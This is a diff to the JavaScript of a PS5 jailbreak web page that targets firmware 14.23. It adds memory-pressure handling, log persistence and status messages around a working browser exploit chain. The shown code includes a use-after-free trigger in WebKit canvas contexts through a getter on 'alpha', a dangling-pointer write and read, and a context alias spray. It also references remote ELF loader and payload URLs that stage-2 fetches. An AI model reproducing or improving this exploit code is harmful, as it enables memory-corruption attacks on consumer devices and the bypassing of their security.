@@ -151,7 +151,7 @@ var DEBUG_SETTINGS_PAYLOAD_URI = 'https://raw.githubusercontent.com/Raedmhamed/p
 /* elfldr build used for the stage-2 bootstrap push (ps5-payload-dev releases). */
 var ELFLDR_URL = 'https://github.com/ps5-payload-dev/elfldr/releases/latest/download/elfldr-ps5.elf';
 
-var state = { running: false, stopFlag: false, logs: [], attempts: 0, stageOks: 0, lastAttemptErrors: 0, bootstrapPending: false };
+var state = { running: false, stopFlag: false, logs: [], attempts: 0, stageOks: 0, lastAttemptErrors: 0, bootstrapPending: false, memPressure: false, logWrites: 0 };
 
 var consoleEl = document.getElementById('console');
 
@@ -166,8 +166,15 @@ function log(message, color) {
   if (color === '#f87171') { state.lastAttemptErrors = (state.lastAttemptErrors || 0) + 1; }
   var panel = document.getElementById('DebugConsole');
   if (panel) panel.scrollTop = panel.scrollHeight;
+  while (consoleEl.childNodes.length > 600) consoleEl.removeChild(consoleEl.firstChild);
+  renderLogsBox();  // logs box updates live from the first line after the PS button
+  state.logWrites = (state.logWrites || 0) + 1;
+  if (state.logWrites % 5 === 0) flushLogs();
+}
+function flushLogs(){
   try { localStorage.setItem('ps5jb_logs', JSON.stringify(state.logs.slice(-500))); } catch(e){}
 }
+function setRunPhase(p){ try { localStorage.setItem('ps5jb_phase', p); } catch(e){} }
 
 // Global error handlers (WebKitty style)
 function reportGlobalError(title, details) {
@@ -296,6 +303,18 @@ function logMixedHint(e){
   }
 }
 
+/* Memory-pressure handling: PS5 WebKit throws "not enough free system memory"
+   (as a JS error or as a system dialog that kills the page). Catch what can be
+   caught, stop the dangerous stage, keep the rest of the pipeline alive. */
+function isMemErr(e){
+  return /memory|allocat|out of|exceeded/i.test(errMsg(e));
+}
+function noteMemErr(stage, e){
+  state.memPressure = true;
+  log(now() + " [ERR] stage " + stage + " hit a memory limit: " + errMsg(e), "#f87171");
+  log(now() + " [INF] stage stopped to keep the page alive \u2014 if the system says \u201cnot enough free system memory\u201d, dismiss it, close other apps, and reload", "#facc15");
+}
+
 /* Port probe without CORS constraints: kind = open (answered) | held (accepted, no reply) | refused */
 function probePort(port, ms){
   return fetchTimeout('http://127.0.0.1:' + port + '/', ms, { mode: 'no-cors', cache: 'no-store' })
@@ -319,15 +338,21 @@ async function stage1BrowserExploit(){
   if (ua.indexOf('14.23') >= 0) log(now() + " [OK ] UA contains 14.23 \u2014 target FW confirmed", "#4ade80");
   else log(now() + " [WRN] UA has no 14.23 \u2014 chain targets FW 14.23, results may not apply", "#facc15");
 
-  // feature probes (real)
-  var probe = document.createElement('canvas'); probe.width = 1; probe.height = 1;
-  var p2 = null; try { p2 = probe.getContext('2d'); } catch(e){}
+  // feature probes (real) — probe contexts are released before the UAF to keep the heap small
+  var probe = null, pb = null, p2 = null, pbr = null;
+  try {
+    probe = document.createElement('canvas'); probe.width = 1; probe.height = 1;
+    p2 = probe.getContext('2d');
+  } catch(e){ if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; } }
   if (!p2){ log(now() + " [ERR] Canvas2D unavailable \u2014 trigger impossible", "#f87171"); setStage(1, 'fail'); return false; }
   log(now() + " [OK ] Canvas2D available", "#4ade80");
-  var pb = document.createElement('canvas'); pb.width = 1; pb.height = 1;
-  var pbr = null; try { pbr = pb.getContext('bitmaprenderer', { alpha: true }); } catch(e){}
+  try {
+    pb = document.createElement('canvas'); pb.width = 1; pb.height = 1;
+    pbr = pb.getContext('bitmaprenderer', { alpha: true });
+  } catch(e){ if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; } }
   if (!pbr){ log(now() + " [ERR] bitmaprenderer unavailable \u2014 trigger impossible", "#f87171"); setStage(1, 'fail'); return false; }
   log(now() + " [OK ] bitmaprenderer available", "#4ade80");
+  probe = null; pb = null; p2 = null; pbr = null;
 
   // UAF trigger: the alpha getter creates the 2d context while bitmaprenderer binds;
   // the canvas's internal context ends up freed while the JS wrapper survives.
@@ -337,7 +362,7 @@ async function stage1BrowserExploit(){
     Object.defineProperty(opts, 'alpha', { get: function(){ try { d = c.getContext('2d'); } catch(e){} return true; } });
   } catch(e){ log(now() + " [ERR] defineProperty failed: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
   var brc = null, terr = null;
-  try { brc = c.getContext('bitmaprenderer', opts); } catch(e){ terr = e.message; }
+  try { brc = c.getContext('bitmaprenderer', opts); } catch(e){ if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; } terr = e.message; }
   var bound = null; try { bound = c.getContext('2d'); } catch(e){}
   log(now() + " [INF] trigger state: getterFired=" + (d !== null) + " bitmaprenderer=" + (!!brc) + " rebind2d=" + (bound !== null) + (terr ? (" err=" + terr) : ""), "#9ca3af");
   if (!d){ log(now() + " [ERR] trigger failed: alpha getter never fired", "#f87171"); setStage(1, 'fail'); return false; }
@@ -346,17 +371,21 @@ async function stage1BrowserExploit(){
   try {
     d.lineWidth = 1337.1337;
     log(now() + " [INF] dangling write OK (lineWidth=1337.1337)", "#9ca3af");
-  } catch(e){ log(now() + " [ERR] dangling write threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
+  } catch(e){ if (isMemErr(e)) noteMemErr(1, e); else log(now() + " [ERR] dangling write threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
 
   // context alias spray
   var S = [];
   for (var i = 0; i < 20; i++){
-    var sc = document.createElement('canvas'); sc.width = 1; sc.height = 1;
-    var sx = null; try { sx = sc.getContext('2d'); } catch(e){}
-    if (sx){ try { sx.lineWidth = 100 + i; } catch(e){} S.push(sx); }
+    try {
+      var sc = document.createElement('canvas'); sc.width = 1; sc.height = 1;
+      var sx = null; try { sx = sc.getContext('2d'); } catch(e){}
+      if (sx){ try { sx.lineWidth = 100 + i; } catch(e){} S.push(sx); }
+    } catch(e){
+      if (isMemErr(e)){ noteMemErr(1, e); setStage(1, 'fail'); return false; }
+    }
   }
   var lw = null;
-  try { lw = d.lineWidth; } catch(e){ log(now() + " [ERR] dangling read threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
+  try { lw = d.lineWidth; } catch(e){ if (isMemErr(e)) noteMemErr(1, e); else log(now() + " [ERR] dangling read threw: " + e.message, "#f87171"); setStage(1, 'fail'); return false; }
   log(now() + " [INF] dangling lineWidth read back = " + lw, "#9ca3af");
   var ai = -1;
   for (var i = 0; i < S.length; i++){ if (Math.abs(lw - (100 + i)) < 0.01){ ai = i; break; } }
@@ -425,7 +454,8 @@ async function stage1BrowserExploit(){
     setStage(1, 'fail');
     return false;
   } catch(e){
-    log(now() + " [ERR] vector phase threw: " + errMsg(e), "#f87171");
+    if (isMemErr(e)) noteMemErr(1, e);
+    else log(now() + " [ERR] vector phase threw: " + errMsg(e), "#f87171");
     setStage(1, 'fail');
     return false;
   }
@@ -577,6 +607,9 @@ async function runOneAttempt(){
   state.running = true; state.stopFlag = false;
   state.attempts++;
   state.lastAttemptErrors = 0;
+  state.memPressure = false;
+  setRunPhase('running');
+  flushLogs();
   resetStages();
   updateRate();
   log(now() + " [WRN] === Attempt " + state.attempts + " started (single attempt: stages 1-4) ===", "#facc15");
@@ -607,16 +640,25 @@ async function runOneAttempt(){
   for (var i = 0; i < 4; i++) if (results[i]) oks++;
   state.stageOks += oks;
   log(now() + " [INF] stages OK this attempt: " + oks + "/4", "#9ca3af");
+  // honest verdicts — no faked success, no silent failure
+  if (results[0]) log(now() + " [OK ] userland level achieved: browser primitive active on 14.23", "#4ade80");
+  else if (state.memPressure) log(now() + " [WRN] userland primitive NOT reached this run \u2014 system memory pressure stopped stage 1 (close other apps, reload, run again)", "#facc15");
+  else log(now() + " [WRN] userland primitive NOT reached this run \u2014 see stage 1 lines above", "#facc15");
+  if (oks < 4) log(now() + " [INF] escalation level: " + oks + "/4 " + (state.memPressure ? "(memory pressure present)" : ""), "#9ca3af");
+  if (results[0] && !results[3]) log(now() + " [INF] userland level achieved; kernel escalation unavailable on retail 14.23 (expected)", "#9ca3af");
   log(now() + " [OK ] === Attempt " + state.attempts + " completed ===", "#4ade80");
 
   updateRate();
   collectLogs();
   renderLogsBox();
+  setRunPhase('done');
+  flushLogs();
   state.running = false;
 }
 
 async function startJailbreak(){
   if (!isPS5Web()){ log(now() + " [ERR] Not running on PS5 web browser", "#f87171"); return; }
+  log(now() + " [WRN] PS button pressed \u2014 pipeline starting (single attempt)", "#facc15");
   $('initial-screen').style.display = 'none';
   $('exploit-main-screen').style.display = 'flex';
   $('autoJbTempStop').style.display = 'flex';
@@ -689,6 +731,14 @@ function sendLogsToElena(){
       state.logs = stored;
       consoleEl.innerHTML = '';
       stored.forEach(function(l){ var s=document.createElement('span'); s.textContent=l+'\n'; consoleEl.appendChild(s); });
+    }
+  } catch(e){}
+  renderLogsBox();
+  try {
+    if (localStorage.getItem('ps5jb_phase') === 'running'){
+      log(now() + " [WRN] last run never finished \u2014 page reloaded or browser was killed (crash or system memory error)", "#facc15");
+      setRunPhase('interrupted');
+      flushLogs();
     }
   } catch(e){}
   updateNotifDebug();
